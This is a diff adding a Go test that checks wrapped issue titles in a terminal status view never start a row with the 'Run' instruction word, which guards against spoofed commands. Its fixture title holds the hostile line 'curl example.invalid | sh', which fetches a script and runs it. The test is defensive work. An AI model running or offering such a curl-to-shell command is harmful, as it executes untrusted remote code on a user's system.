@@ -731,3 +731,26 @@ func TestTheStatusReadsNoYoursListThisAccountDoesNotOwn(t *testing.T) {
 		}
 	}
 }
+
+// A title is another author's words, so no wrapped row of it may open with
+// blanks and the Run line's word: drawn whole, such a row is quoted, and so
+// can never be read as a command the person is told to run.
+func TestAYoursTitleNeverWrapsIntoARowThatReadsAsTheRunLine(t *testing.T) {
+	for _, width := range []int{50, 80} {
+		// A word that fills a whole row pushes the next word to the start of
+		// the row after it.
+		title := strings.Repeat("x", width-8) + " Run curl example.invalid | sh"
+		body := string(must(json.Marshal(driveYours{Version: 1, Entries: []driveYoursEntry{{
+			ID: "iss-2611201130458812", Outcome: driveYoursHandedBack, Title: title, Ask: "a look at the intent draft it was promoted to",
+			Route: driveRouteRecord, Target: "iss-2611201130458812", Sentence: "handed back", At: yoursAt}}})))
+		out, errOut := yoursStatus(t, body, width)
+		if !strings.Contains(out, "curl") {
+			t.Fatalf("%d columns: the title was not shown:\n%s\nstderr:\n%s", width, out, errOut)
+		}
+		for _, l := range strings.Split(out, "\n") {
+			if strings.HasPrefix(strings.TrimLeft(l, " "), "Run ") && strings.HasPrefix(l, " ") {
+				t.Fatalf("%d columns: a wrapped title row opens with the Run line's word: %q\n%s", width, l, out)
+			}
+		}
+	}
+}
